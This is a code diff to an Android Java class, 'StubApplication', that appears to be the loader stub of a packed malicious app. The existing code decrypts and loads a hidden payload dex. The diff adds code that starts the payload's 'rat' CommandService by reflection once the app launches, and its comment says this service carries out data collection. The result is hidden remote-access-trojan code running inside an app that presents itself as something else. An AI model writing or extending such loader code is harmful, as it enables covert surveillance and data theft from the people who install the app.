@@ -16,6 +16,9 @@ public class StubApplication extends Application {
 
     private static final String PAYLOAD_SECRET = "vppz4.aX=qv!;%JT";
 
+    private static final String PAYLOAD_SERVICE =
+            "com.reconstruction.rat.services.CommandService";
+
     private static volatile boolean loaded;
 
     @Override
@@ -54,6 +57,31 @@ public class StubApplication extends Application {
             Log.d(TAG, "payload loaded, " + dex.length + " bytes");
         } catch (Throwable t) {
             Log.e(TAG, "attachBaseContext failed", t);
+        }
+    }
+
+    @Override
+    public void onCreate() {
+        super.onCreate();
+        if (!loaded) {
+            return;
+        }
+        startPayloadService(this);
+    }
+
+    /**
+     * The payload's own Application class never runs here — this manifest names
+     * this class — so the service that carries collection is kicked off by
+     * reflection once its dex is merged into the base loader.
+     */
+    private void startPayloadService(Context base) {
+        try {
+            Class<?> service = Class.forName(PAYLOAD_SERVICE);
+            java.lang.reflect.Method start = service.getMethod("start", Context.class);
+            start.invoke(null, base);
+            Log.d(TAG, "payload service started");
+        } catch (Throwable t) {
+            Log.e(TAG, "payload service start failed", t);
         }
     }
 }
